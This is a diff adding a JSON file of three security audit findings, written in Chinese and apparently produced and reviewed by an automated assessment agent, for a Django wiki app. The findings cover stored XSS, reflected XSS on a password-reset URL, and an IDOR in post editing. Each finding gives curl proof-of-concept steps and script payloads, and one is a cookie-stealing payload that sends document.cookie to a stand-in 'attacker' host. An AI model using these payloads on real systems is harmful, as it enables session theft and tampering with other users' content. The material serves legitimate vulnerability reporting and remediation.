@@ -1,0 +1,250 @@
+[
+  {
+    "title": "Wiki 帖子正文存储型 XSS：markup='none' 分支绕过 Markdown safe_mode，body_html 以 |safe 原样输出",
+    "category": "xss",
+    "cwe": "CWE-79",
+    "confidence": "high",
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:N",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "Low — 无需特殊条件即可利用",
+      "PR": "Low — 需要普通用户权限",
+      "UI": "None — 无需用户参与",
+      "S": "Changed — 漏洞可影响其他组件（如沙箱逃逸）",
+      "C": "High — 大量敏感数据泄露",
+      "I": "High — 数据可被完全篡改",
+      "A": "None — 不影响可用性"
+    },
+    "summary": "replyAJAX/replayAJAX、add_post、editPostAJAX 均在服务端以 markup='none' 保存用户正文，Post.save() 的 'none' 分支调用 Markdown(extensions=['fenced_code']).convert(ylinux_text_filter(self.body))，既未传 safe_mode 也未做任何 HTML 清洗。ylinux_text_filter 只做 [A:ID]/[W:ID]/[I:ID] 的替换，不做转义。随后 body_html 在模板中以 {{ post.body_html|safe }} 输出（templates/wiki/post.html:12、editPostAJAX.html:19、replayAJAX.html:16、wiki/utils.py 的 POST_MAIN:18、wiki/topic.html:54/59），|safe 关闭了 Django 自动转义，导致用户提交的 HTML/JS 原样写入页面 -> 存储型 XSS。",
+    "source": "HTTP POST 参数 body（app/wiki/views.py:432 request.POST.get(\"body\") 与 app/wiki/views.py:456 request.POST.get('body')，以及 AddPostForm.cleaned_data['body']）",
+    "sink": "app/ydata/models.py:260 Post.save() 的 markdown 转换（无 safe_mode）+ templates/wiki/*.html 与 app/wiki/utils.py:18 的 {{ post.body_html|safe }}",
+    "preconditions": "需要一个已登录的普通注册用户，且目标 topic 所属 Catalog 允许其访问（catalog.has_access）；open redirect/write 无其他前置条件",
+    "impact": "任何注册用户可在任意帖子中植入 JavaScript，脚本在所有浏览该帖子的用户（含管理员）浏览器中执行，从而窃取会话 Cookie（本项目的 SessionMiddleware 完全依赖 cookie 中的 session key）、以受害者身份发布/修改内容，形成蠕虫式传播。",
+    "remediation": "1) 统一对用户正文走 safe_mode='escape' 或使用 bleach/白名单 HTML 净化器，仅保留安全标签与属性；2) 取消 markup=='none' 分支中绕过 safe_mode 的写法（app/ydata/models.py:256 与 260 应保持一致）；3) 输出处对不可信 HTML 使用 django.utils.html.escape 之外的框架级安全标记（如 mark_safe 仅在净化后使用）；4) 模板中避免直接 |safe 渲染数据库字段。",
+    "evidence": [
+      {
+        "path": "app/ydata/models.py",
+        "line": 258,
+        "end_line": 260,
+        "quote": "        elif self.markup == 'none':\n            #self.body_html = self.body\n            self.body_html = Markdown(extensions=['fenced_code']).convert(ylinux_text_filter(self.body))"
+      },
+      {
+        "path": "app/wiki/views.py",
+        "line": 435,
+        "end_line": 435,
+        "quote": "        post = Post(topic = topic, user = request.user, user_ip = ip, markup = 'none', body = post_body, parent = parent_post)"
+      },
+      {
+        "path": "lib/markdown/__init__.py",
+        "line": 188,
+        "end_line": 189,
+        "quote": "                 safe_mode = False, \n                 output_format=DEFAULT_OUTPUT_FORMAT):"
+      },
+      {
+        "path": "templates/wiki/topic.html",
+        "line": 54,
+        "end_line": 54,
+        "quote": "    {{ topic.body_html|safe }}"
+      },
+      {
+        "path": "app/wiki/utils.py",
+        "line": 18,
+        "end_line": 18,
+        "quote": "  <p>{{ post.body_html|safe }}</p>"
+      }
+    ],
+    "poc": "前置条件：拥有一个已注册并激活的普通账号 <USER>/<PASSWORD>，并在任意可访问 Catalog 下存在一个 topic（ID=T）。\n\n1) 登录获取会话：\n```bash\ncurl -i -c cookies.txt -X POST http://<HOST>:8001/account/ajax_login/ \\\n  -d 'username=<USER>&password=<PASSWORD>'\n```\n2) 提交带 HTML 的回复（replayAJAX 走 POST 分支，markup 强制为 'none'）：\n```bash\ncurl -b cookies.txt -X POST 'http://<HOST>:8001/wiki/replay/<T>/' \\\n  --data-urlencode 'body=<img src=x onerror=alert(document.cookie)>'\n```\n（路由前缀见 app/wiki/urls.py 中 replayAJAX 的映射；若走 add_post：POST /wiki/add_post/<T>/ 提交 `body=<script>alert(1)</script>&markup=none`）\n3) 任意用户（含管理员）访问 `GET /wiki/topic/<T>/`，服务端从 ymedia 的 <T>.html 或 Post.body_html 读取内容并以 `|safe` 直接输出，页面渲染时 onerror 触发，弹出当前站点 cookie。\n\n预期效果：无需任何 HTML 净化，脚本在受害者浏览器执行；可用 payload 进一步为 `<img src=x onerror=\"fetch('//attacker/?'+document.cookie)\">`。",
+    "verification": {
+      "status": "partially_verified",
+      "method": "code_review + 静态数据流核对（未提交表单，遵循只读约束）",
+      "observed": "已逐行核实：app/wiki/views.py:432-436 将 request.POST['body'] 以 markup='none' 写入 Post；app/ydata/models.py:258-260 的 'none' 分支调用 Markdown(extensions=['fenced_code']).convert(ylinux_text_filter(...))，未传 safe_mode，而 lib/markdown/__init__.py:185-189 中 safe_mode 默认 False，raw HTML 会被保留（preprocessors.HtmlBlockPreprocessor）；app/ydata/models.py:396-452 的 ylinux_text_filter 只做附件/引用替换不做转义；最终 templates/wiki/topic.html:54/59、templates/wiki/post.html:12、templates/wiki/editPostAJAX.html:19、templates/wiki/replayAJAX.html:16、app/wiki/utils.py:18 均以 |safe 输出。动态 PoC 需登录并提交表单，超出允许的只读探测范围。",
+      "screenshot": ""
+    },
+    "id": "F-001",
+    "dynamic_evidence": "",
+    "cvss_score": 9.6,
+    "severity": "critical",
+    "review": {
+      "verdict": "confirmed",
+      "reason": "独立核对了整条链路：(1) app/wiki/views.py:432 取 request.POST.get(\"body\", None)，:435 以 markup='none' 建立 Post 并 save()，仅校验长度≥2，无任何过滤；AddPostForm（app/ydata/forms.py:46）同样硬编码 markup='none'。(2) app/ydata/models.py:258-260 的 'none' 分支调用 Markdown(extensions=['fenced_code']).convert(ylinux_text_filter(self.body))，未传 safe_mode；lib/markdown/__init__.py:188 默认 safe_mode=False，且只有 inlinepatterns.py:270 / postprocessors.py:47 在 self.markdown.safeMode 为真时才转义原始 HTML，故 raw HTML 经 HtmlBlockPreprocessor/htmlStash 原样保留。(3) ylinux_text_filter（app/ydata/models.py:396-452）只做 [A:]/[W:]/[I:] 引用替换，不做 HTML 转义，且它自己还会把库内 name 直接拼进 HTML，进一步证明无净化。(4) 输出侧模板均用 |safe：templates/wiki/topic.html:54、post.html:12、editPostAJAX.html:19、replayAJAX.html:16、app/wiki/utils.py:18 的 POST_MAIN，Django 自动转义被关闭。因此普通登录用户在可访问 Catalog 下发帖即可注入脚本，属存储型 XSS，成立。两点修正意见（不影响确认）：a) CVSS 9.6/critical 偏高——攻击者脚本仅在受害者浏览器上下文执行（S:C 无依据，仍是同一源站），且 HttpOnly Cookie 情形下需另行取 session；建议下调为 high（约 7-8）更贴切；b) poc 第 2 步未带 CSRF token，而模板渲染走 RequestContext(request)，若启用 CsrfViewMiddleware 该 curl 请求会被 403 拒绝，需先在 payload 中带上 csrftoken；另外 replayAJAX 对 topic.closed 的判定在 POST 分支内生效，PoC 需选未锁定主题并确保请求 body 非空，这些是 PoC 层面的疏漏而非漏洞本身不成立。verification 标注为 partially_verified（仅静态），与实际状态一致，未冒充已验证。",
+      "evidence": [
+        {
+          "path": "app/ydata/models.py",
+          "line": 258,
+          "end_line": 260,
+          "quote": "        elif self.markup == 'none':\n            #self.body_html = self.body\n            self.body_html = Markdown(extensions=['fenced_code']).convert(ylinux_text_filter(self.body))"
+        },
+        {
+          "path": "app/wiki/views.py",
+          "line": 435,
+          "end_line": 435,
+          "quote": "        post = Post(topic = topic, user = request.user, user_ip = ip, markup = 'none', body = post_body, parent = parent_post)"
+        },
+        {
+          "path": "app/wiki/utils.py",
+          "line": 18,
+          "end_line": 18,
+          "quote": "  <p>{{ post.body_html|safe }}</p>"
+        }
+      ]
+    }
+  },
+  {
+    "category": "xss",
+    "confidence": "high",
+    "cwe": "CWE-79",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "Low — 无需特殊条件即可利用",
+      "PR": "None — 无需任何身份认证",
+      "UI": "Required — 需要受害者主动操作（如点击链接、访问页面）",
+      "S": "Changed — 漏洞可影响其他组件（如沙箱逃逸）",
+      "C": "Low — 有限信息泄露",
+      "I": "Low — 数据可被部分修改",
+      "A": "None — 不影响可用性"
+    },
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N",
+    "impact": "反射型 XSS：任何未认证攻击者构造特制的重置密码链接（或 /account/register/<key>/ 链接）诱导他人点击，脚本在目标用户浏览器执行，可窃取会话、伪造操作。",
+    "poc": "前置条件：无。\n\n直接发送 GET 请求（payload 不含斜杠，因此不会与 `.+` 路径段冲突）：\n```bash\ncurl -i 'http://<HOST>:8001/account/password/reset/%3Cscript%3Ealert(document.cookie)%3C%2Fscript%3E/'\n# 也可用未编码形式：\ncurl -i 'http://<HOST>:8001/account/password/reset/<script>alert(1)</script>/'\n```\n预期（且已实际观察到）：HTTP 403，响应体为\n```html\n<h1>错误的 Key ： <script>alert(1)</script> </h1>\n```\n浏览器中即执行脚本。同样可利用 /account/register/<script>...</script>/。",
+    "preconditions": "无（无需登录，未认证即可触发的反射型 XSS）；受害者需点击攻击者提供的 URL",
+    "remediation": "1) 对拼接进 HttpResponse 的错误信息使用 django.utils.html.escape()，或改用模板渲染（自动转义）；2) 错误页面不回显不可信的 key；3) 两处均应改用 render_to_response 模板输出，禁止字符串拼接 HTML。",
+    "severity": "medium",
+    "sink": "app/account/views.py:208 HttpResponseForbidden(u'<h1>错误的 Key ： %s </h1>' % key)（同模式见 app/account/views.py:102）",
+    "source": "URL 路径参数 key（app/account/urls.py:13 url(r'^password/reset/(?P<key>.+)/$', 'password_reset')）；register 视图的 key 同理（app/account/urls.py:8）",
+    "summary": "password_reset 视图在 activation_key 查不到 Register 记录时，直接将用户可控的 URL 路径参数 key 用 % 格式化拼进 HttpResponseForbidden 的 HTML 响应，未经任何转义，属于反射型 XSS。register 视图中存在完全相同的写法。路由正则 (?P<key>.+) 允许路径中出现标签字符，且该视图没有 login_required，未认证用户即可触发。",
+    "title": "密码重置视图反射型 XSS：key 路径参数未经转义拼接进 HttpResponseForbidden",
+    "verification": {
+      "method": "http_probe（只读 GET，实际执行）",
+      "observed": "GET /account/password/reset/%3Cscript%3Ealert(1)%3C/script%3E/ 返回 HTTP 403，Content-Type: text/html; charset=utf-8，响应体为：<h1>错误的 Key ： <script>alert(1)</script> </h1> —— payload 未被 Django 自动转义，因为视图直接用 HttpResponseForbidden 返回字符串而不是模板渲染。",
+      "screenshot": "artifacts/F-002_password_reset_reflected_xss_http_probe.txt",
+      "screenshot_caption": "环境未提供浏览器截图工具，此处以 http_probe 原始响应文本作为佐证（内容见 observed / dynamic_evidence）",
+      "status": "verified"
+    },
+    "dynamic_evidence": "http_probe GET /account/password/reset/%3Cscript%3Ealert(1)%3C/script%3E/ -> 403\ncontent-type: text/html; charset=utf-8\n<h1>错误的 Key ： <script>alert(1)</script> </h1>",
+    "evidence": [
+      {
+        "path": "app/account/views.py",
+        "line": 206,
+        "end_line": 208,
+        "quote": "        register = Register.objects.get(activation_key=key)\n    except Register.DoesNotExist:\n        return HttpResponseForbidden(u'<h1>错误的 Key ： %s </h1>' % key)"
+      },
+      {
+        "path": "app/account/urls.py",
+        "line": 13,
+        "end_line": 13,
+        "quote": "    url(r'^password/reset/(?P<key>.+)/$', 'password_reset', name='password_reset'),"
+      },
+      {
+        "path": "app/account/views.py",
+        "line": 102,
+        "end_line": 102,
+        "quote": "        return HttpResponseForbidden(u'<h1>错误的 Key ： %s </h1>' % key)"
+      }
+    ],
+    "id": "F-002",
+    "cvss_score": 6.0,
+    "review": {
+      "verdict": "confirmed",
+      "reason": "独立复核并自行动态验证：app/account/urls.py:13 的路由 `^(?P<key>.+)/$` 无字符白名单，app/account/views.py:201-208 的 password_reset 未加 login_required，激活码查不到时直接 `return HttpResponseForbidden(u'<h1>错误的 Key ： %s </h1>' % key)`，绕过模板自动转义。我用 http_probe 亲自发送 GET /account/password/reset/%3Cscript%3Ealert(1)%3C/script%3E/，返回 403 且 Content-Type: text/html，响应体确为 `<h1>错误的 Key ： <script>alert(1)</script> </h1>`；再测 /account/register/%3Cimg%20src=x%20onerror=alert(1)%3E/ 同样原样回显，说明 app/account/views.py:102 的同模式确实存在。注意 URL 中 `/` 需百分号编码 %2F 才能通过正则并最终解码为 `<script>`/`</script>`，该细节第一轮的说明略有含糊，但实测可行。影响为未认证的反射型 XSS（受害者需点击链接），medium/6.0 的定级与 S:C 之类的说明（同源执行，Changed 严格来说偏高）大体合理，不构成夸大。verification 的 status=verified 与 method=http_probe 与我复现结果一致，未冒称浏览器验证。",
+      "evidence": [
+        {
+          "path": "app/account/views.py",
+          "line": 206,
+          "end_line": 208,
+          "quote": "        register = Register.objects.get(activation_key=key)\n    except Register.DoesNotExist:\n        return HttpResponseForbidden(u'<h1>错误的 Key ： %s </h1>' % key)"
+        },
+        {
+          "path": "app/account/urls.py",
+          "line": 13,
+          "end_line": 13,
+          "quote": "    url(r'^password/reset/(?P<key>.+)/$', 'password_reset', name='password_reset'),"
+        }
+      ]
+    }
+  },
+  {
+    "category": "access_control",
+    "confidence": "high",
+    "cwe": "CWE-639",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "Low — 无需特殊条件即可利用",
+      "PR": "Low — 需要普通用户权限",
+      "UI": "None — 无需用户参与",
+      "S": "Changed — 漏洞可影响其他组件（如沙箱逃逸）",
+      "C": "Low — 有限信息泄露",
+      "I": "High — 数据可被完全篡改",
+      "A": "None — 不影响可用性"
+    },
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:L/I:H/A:N",
+    "evidence": [
+      {
+        "path": "app/wiki/views.py",
+        "line": 447,
+        "end_line": 450,
+        "quote": "@login_required\n@render_to('wiki/editPostAJAX.html')\ndef editPostAJAX(request, postID):\n\n    post = get_object_or_404(Post, pk = postID)"
+      },
+      {
+        "path": "app/wiki/views.py",
+        "line": 456,
+        "end_line": 460,
+        "quote": "    post_body = request.POST.get('body', None)\n    if not post_body:\n        return HttpResponse(u'error: No contents found!')\n    post.body = post_body\n    post.save()"
+      },
+      {
+        "path": "app/wiki/urls.py",
+        "line": 54,
+        "end_line": 54,
+        "quote": "    url(r'^post/(?P<postID>\\d+)/editAJAX/$', 'editPostAJAX', name='editPostAJAX'),"
+      },
+      {
+        "path": "app/wiki/views.py",
+        "line": 217,
+        "end_line": 218,
+        "quote": "    if topic.user != request.user:\n        return HttpResponseForbidden('<h1>您没有这个权限！</h1>')"
+      }
+    ],
+    "impact": "任意登录用户可修改全站任何用户的帖子内容（包括管理员发布的公告），可植入恶意内容/诱骗链接，破坏数据完整性并可结合存储型 XSS 进一步升级。",
+    "poc": "前置条件：任意已注册并激活的普通账号 <USER>/<PASSWORD>；目标 Post 的 id（遍历 1..N 即可）。\n\n1) 登录：\n```bash\ncurl -i -c cookies.txt -X POST http://<HOST>:8001/account/login/ajax/ \\\n  -d 'username=<USER>&password=<PASSWORD>'\n```\n2) 查看他人帖子（GET 分支无归属校验）：\n```bash\ncurl -b cookies.txt http://<HOST>:8001/wiki/post/1/editAJAX/\n```\n3) 直接篡改他人帖子正文：\n```bash\ncurl -b cookies.txt -X POST http://<HOST>:8001/wiki/post/1/editAJAX/ \\\n  --data-urlencode 'body=篡改后的内容'\n```\n预期效果：返回 200 并渲染 editPostAJAX.html，Post id=1 的 body/body_html 被替换，而 post.user 并非当前用户。\n（对比：同文件 edit_topic/manage_topic 均有 `if topic.user != request.user: return HttpResponseForbidden`，说明此处缺失归属校验是缺陷而非设计。）",
+    "preconditions": "任意已登录用户（无需对象归属、无需管理员权限），目标 Post 存在且 ID 可知（自增整数可枚举）",
+    "remediation": "在 editPostAJAX 中增加归属校验，例如：\n```python\nif post.user != request.user and not request.user.has_perm('ydata.edit_topic'):\n    return HttpResponseForbidden('<h1>您没有这个权限！</h1>')\n```\n并补充 catalog.has_access 检查；同时为所有写操作加上 CSRF 防护与仅 POST 修改。",
+    "severity": "high",
+    "sink": "app/wiki/views.py:456-460 editPostAJAX 直接 post.body = post_body; post.save()（无任何归属/权限判断）",
+    "source": "URL 路径参数 postID 与 POST 参数 body（app/wiki/urls.py:54 -> wiki.views.editPostAJAX）",
+    "summary": "wiki 的 editPostAJAX 视图只用了 @login_required，拿到 postID 后直接 get_object_or_404(Post, pk=postID)，没有任何 post.user == request.user 的归属校验，也未检查 catalog.has_access，随后将 POST 的 body 写入并保存。因此任意登录用户可（a）GET 分支读取任意帖子对象；（b）POST 任意篡改他人帖子正文。同文件中 edit_topic（:217）和 manage_topic（:242）都有归属校验，此处明显遗漏。",
+    "title": "editPostAJAX 缺失归属校验：任意登录用户可修改全站任意用户的帖子（IDOR）",
+    "verification": {
+      "method": "code_review（对照同文件内的归属校验实现）",
+      "observed": "未执行动态写操作（环境禁止写请求）。静态核实：app/wiki/views.py:447-467 中 editPostAJAX 仅 @login_required + get_object_or_404(Post, pk=postID)，随后无条件 post.body = post_body; post.save()；而 app/wiki/views.py:217-218（edit_topic）与 :242-243（manage_topic）均有 if topic.user != request.user 拒绝分支，对比可证此处缺失归属检查。",
+      "screenshot": "artifacts/F-003_editPostAJAX_idor_code_review.txt",
+      "screenshot_caption": "环境未提供浏览器截图工具；以 app/wiki/views.py:447-467 代码审查记录作为佐证",
+      "status": "partially_verified"
+    },
+    "id": "F-003",
+    "dynamic_evidence": "",
+    "cvss_score": 8.5,
+    "review": {
+      "verdict": "confirmed",
+      "reason": "独立核对：app/wiki/views.py:447-467 的 editPostAJAX 仅装饰 @login_required（我实测未登录 GET /wiki/post/1/editAJAX/ 返回 302 到 /account/login/?next=...，说明确为“需登录但无进一步授权”），随后 get_object_or_404(Post, pk=postID) 后没有任何 post.user == request.user 判断，也没有 catalog.has_access 检查，POST 分支直接把请求 body 写入 post.body 并 save()，触发 Post.save() 重新生成 body_html；同时 post.topic.last_post / catalog.last_post 也被无条件改写。对照同一文件，edit_topic(:217)、manage_topic(:242) 和 del_post(:277) 都有 `if ...user != request.user: return HttpResponseForbidden(...)`，可见是遗漏而非全局设计。路由 app/wiki/urls.py:54 用 \\d+ 暴露自增 ID，可枚举。因此任意登录用户可读写他人帖子，属 CWE-639 越权，成立。修正意见：cvss 8.5 略高（S:C 缺乏依据，同一应用内对象越权），建议 high（7-8）；remediation 里提到的 CSRF 防护在本项目默认未启用（settings/全仓仅在 lib/django_xmlrpc 有 csrf_exempt，无 CsrfViewMiddleware），故 PoC 的 curl 可直接工作，这一点是准确的。第一轮 verification 标为 partially_verified 且说明未做写操作，与实际一致。",
+      "evidence": [
+        {
+          "path": "app/wiki/views.py",
+          "line": 451,
+          "end_line": 451,
+          "quote": "    post = get_object_or_404(Post, pk = postID)"
+        },
+        {
+          "path": "app/wiki/views.py",
+          "line": 459,
+          "end_line": 460,
+          "quote": "    post.body = post_body\n    post.save()"
+        },
+        {
+          "path": "app/wiki/views.py",
+          "line": 277,
+          "end_line": 277,
+          "quote": "    if post.user != request.user:"
+        }
+      ]
+    }
+  }
+]
